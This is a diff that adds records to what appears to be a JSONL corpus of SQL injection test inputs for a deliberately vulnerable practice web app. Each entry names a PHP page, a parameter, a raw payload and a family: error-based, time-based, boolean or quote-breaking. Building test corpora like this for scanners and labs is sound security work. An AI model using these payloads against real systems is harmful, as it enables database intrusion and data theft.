@@ -56,3 +56,8 @@
 {"path": "/sqli_17.php", "method": "GET", "location": "header", "param": "User-Agent", "raw": "x' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "x' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
 {"path": "/sqli_17.php", "method": "GET", "location": "header", "param": "User-Agent", "raw": "x' AND SLEEP(1)-- ", "decoded": "x' AND SLEEP(1)-- ", "family": "time"}
 {"path": "/sqli_17.php", "method": "GET", "location": "header", "param": "User-Agent", "raw": "x' OR '1'='1'-- ", "decoded": "x' OR '1'='1'-- ", "family": "boolean"}
+{"path": "/sqli_1.php", "method": "GET", "location": "query", "param": "title", "raw": "Iron%'#", "decoded": "Iron%'#", "family": "quote_break", "extra": {"action": "search"}}
+{"path": "/sqli_2.php", "method": "GET", "location": "query", "param": "movie", "raw": "1#", "decoded": "1#", "family": "quote_break", "extra": {"action": "go"}}
+{"path": "/sqli_7.php", "method": "POST", "location": "body-form", "param": "entry", "raw": "x', 'bee')#", "decoded": "x', 'bee')#", "family": "quote_break", "extra": {"blog": "add"}}
+{"path": "/sqli_11.php", "method": "GET", "location": "query", "param": "title", "raw": "Iron%')-- ", "decoded": "Iron%')-- ", "family": "quote_break", "extra": {"action": "search"}}
+{"path": "/sqli_14.php", "method": "GET", "location": "query", "param": "title", "raw": "Iron')-- ", "decoded": "Iron')-- ", "family": "quote_break", "extra": {"action": "search"}}
